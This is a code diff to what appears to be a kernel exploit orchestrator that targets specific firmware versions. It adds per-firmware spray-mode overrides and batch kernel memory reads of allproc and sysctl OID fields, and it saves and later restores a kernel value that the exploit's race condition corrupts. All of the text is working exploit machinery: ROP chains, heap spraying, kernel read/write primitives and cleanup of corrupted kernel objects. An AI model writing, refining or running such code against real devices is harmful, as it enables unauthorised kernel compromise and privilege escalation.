@@ -26,7 +26,7 @@ from rop import (
 )
 from chains.relapse_stages import RelapseStageMixin
 
-from chains.relapse_offsets import RELAPSE_OFFSETS, RELAPSE_TUNE
+from chains.relapse_offsets import RELAPSE_OFFSETS, RELAPSE_TUNE, RELAPSE_TUNE_OVERRIDES
 
 POST_RETURN_REPAIR_SHA256 = '7399f735f4ccb13e87c42ed2bb226262232b06111f27466269c1abd110ec3045'
 POST_RETURN_REPAIR_OFFSET = 0x2000
@@ -97,13 +97,14 @@ class RelapseOrchestrator(RelapseStageMixin):
             raise ValueError(f'No relapse offsets for firmware {fw.version}')
         self.ro = ro
         self.tune = dict(RELAPSE_TUNE)
+        self.tune.update(RELAPSE_TUNE_OVERRIDES.get(fw.version, {}))
         if spray_mode is not None:
             self.tune['spray_mode'] = spray_mode
         required = (ro['oid_original_kind'] >> 24) - (ro['oid_writable_kind'] >> 24)
         min_waiters = required + 2
         if self.tune['waiters'] < min_waiters:
             self.tune['waiters'] = min_waiters
-        if required > 1 and self.tune['spray_mode'] == 'aio':
+        if required > 1 and self.tune['spray_mode'] == 'aio' and spray_mode is None:
             self.tune['spray_mode'] = 'sendmsg'
         self.spray_fd = None
 
@@ -477,6 +478,9 @@ class RelapseOrchestrator(RelapseStageMixin):
         # ── Save OID values + read kernel globals in one batch ──
         oid_c_arg1_addr = self.kbase + ro['oid_c']['arg1']
         allproc_sym = self.kbase + self.ko['allproc']
+        # Save oid_a arg2 (deadSink target) — the race may decrement it
+        # on "miss" hits, so we restore the original value afterwards.
+        oid_a_arg2 = self.kbase + ro['oid_a']['deadSink']
         bulk = kread32_batch([
             self.kbase + ro['oid_a']['arg1'],      # [0]
             self.kbase + ro['oid_a']['arg1'] + 4,   # [1]
@@ -485,11 +489,13 @@ class RelapseOrchestrator(RelapseStageMixin):
             oid_c_arg1_addr,                         # [4]
             oid_c_arg1_addr + 4,                     # [5]
             allproc_sym, allproc_sym + 4,            # [6,7]
+            oid_a_arg2, oid_a_arg2 + 4,              # [8,9]
         ])
         saved_oid_a_arg1 = [bulk[0], bulk[1]]
         saved_oid_b_arg1 = [bulk[2], bulk[3]]
         saved_oid_c_arg1 = [bulk[4], bulk[5]]
         allproc_head = bulk[6] | (bulk[7] << 32)
+        saved_oid_a_arg2 = [bulk[8], bulk[9]]
         _phase('oid_saves+globals')
         print(f'  allproc: 0x{allproc_head:x}')
 
@@ -696,13 +702,13 @@ class RelapseOrchestrator(RelapseStageMixin):
             (oid_c_kind_addr, ro['oid_original_kind']),
             (oid_c_arg1_addr, saved_oid_c_arg1[0]),
             (oid_c_arg1_addr + 4, saved_oid_c_arg1[1]),
-            (maxcpus_oid + 0x58, 0),
-            (maxcpus_oid + 0x5C, 0),
+            (maxcpus_oid + 0x58, 0), (maxcpus_oid + 0x5C, 0),
             (oid_b_kind, ro['oid_original_kind']),
             (oid_b_arg1, saved_oid_b_arg1[0]),
             (oid_b_arg1 + 4, saved_oid_b_arg1[1]),
-            (cpus_oid + 0x58, 0),
-            (cpus_oid + 0x5C, 0),
+            (oid_a_arg2, saved_oid_a_arg2[0]),
+            (oid_a_arg2 + 4, saved_oid_a_arg2[1]),
+            (cpus_oid + 0x58, 0), (cpus_oid + 0x5C, 0),
             (oid_a_kind, ro['oid_original_kind']),
             (oid_a_arg1, saved_oid_a_arg1[0]),
             (oid_a_arg1 + 4, saved_oid_a_arg1[1]),
